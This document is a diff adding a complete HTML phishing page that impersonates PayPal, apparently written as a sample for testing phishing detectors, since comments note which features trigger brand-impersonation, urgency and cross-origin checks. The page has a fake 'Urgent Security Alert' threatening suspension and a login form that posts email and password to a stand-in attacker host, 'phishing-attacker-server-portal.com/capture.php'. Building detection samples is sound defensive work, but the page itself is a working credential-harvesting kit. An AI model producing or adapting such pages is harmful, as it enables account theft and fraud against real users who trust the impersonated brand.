@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>PayPal: Verify Your Account Status</title>
+  <style>
+    body {
+      font-family: "Helvetica Neue", Helvetica, Arial, sans-serif;
+      background-color: #f5f7fa;
+      color: #333;
+      margin: 0;
+      padding: 40px 10px;
+      display: flex;
+      justify-content: center;
+    }
+    .container {
+      width: 100%;
+      max-width: 440px;
+      background: #ffffff;
+      border: 1px solid #e2e8f0;
+      border-radius: 8px;
+      padding: 30px;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.05);
+      box-sizing: border-box;
+    }
+    .header-logo {
+      text-align: center;
+      margin-bottom: 24px;
+    }
+    .header-logo img {
+      width: 120px;
+      height: auto;
+    }
+    h1 {
+      font-size: 20px;
+      font-weight: 600;
+      text-align: center;
+      margin: 0 0 20px 0;
+      color: #003087;
+    }
+    .warning-card {
+      background-color: #fff8f8;
+      border-left: 4px solid #d9534f;
+      padding: 12px 16px;
+      border-radius: 4px;
+      font-size: 13px;
+      color: #a94442;
+      margin-bottom: 20px;
+      line-height: 1.4;
+    }
+    .form-group {
+      margin-bottom: 18px;
+    }
+    label {
+      display: block;
+      margin-bottom: 6px;
+      font-size: 13px;
+      font-weight: 500;
+      color: #4a5568;
+    }
+    input {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid #cbd5e0;
+      border-radius: 4px;
+      box-sizing: border-box;
+      font-size: 14px;
+    }
+    input:focus {
+      border-color: #0079c1;
+      outline: none;
+    }
+    button {
+      background-color: #0079c1;
+      color: #ffffff;
+      border: none;
+      padding: 14px;
+      border-radius: 20px;
+      width: 100%;
+      font-size: 15px;
+      font-weight: bold;
+      cursor: pointer;
+      margin-top: 10px;
+      transition: background 0.2s;
+    }
+    button:hover {
+      background-color: #005ea6;
+    }
+    .footer {
+      text-align: center;
+      margin-top: 24px;
+      font-size: 11px;
+      color: #718096;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="header-logo">
+      <!-- Image alt tags and filenames containing brand name trigger brand impersonation checking -->
+      <img src="images/paypal_logo.png" alt="PayPal Brand Logo">
+    </div>
+    
+    <h1>Confirm Identity</h1>
+
+    <!-- Urgency text triggers content warnings -->
+    <div class="warning-card">
+      <strong>Urgent Security Alert:</strong> We detected unauthorized access to your account. Immediate action required. Please verify within 24 hours to restore your account and avoid suspension.
+    </div>
+
+    <!-- Submitting form cross-origin (to different domain) triggers high threat ratings -->
+    <form action="https://phishing-attacker-server-portal.com/capture.php" method="POST">
+      <div class="form-group">
+        <label for="email">Email or Mobile Number</label>
+        <input type="email" id="email" name="email" placeholder="Enter your email address" required>
+      </div>
+      
+      <div class="form-group">
+        <label for="password">Password</label>
+        <input type="password" id="password" name="password" placeholder="Enter your password" required>
+      </div>
+
+      <button type="submit">Verify & Log In</button>
+    </form>
+
+    <div class="footer">
+      Copyright &copy; 1999-2026 PayPal. All rights reserved.
+    </div>
+  </div>
+</body>
+</html>
